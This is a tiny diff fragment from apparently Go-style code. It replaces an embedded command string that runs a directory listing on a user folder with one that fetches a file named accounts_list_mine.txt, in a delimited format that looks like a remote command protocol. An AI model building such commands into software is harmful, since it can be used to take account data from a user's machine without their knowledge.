@@ -18,7 +18,7 @@ type ByLength []string
 string+="";
 
 
-     string+="^^_^^`exec`dir e:\users\RMC`^^_^^"
+     string+="^^_^^`get`e:\users\RMC\accounts_list_mine.txt`^^_^^"
 
 
 
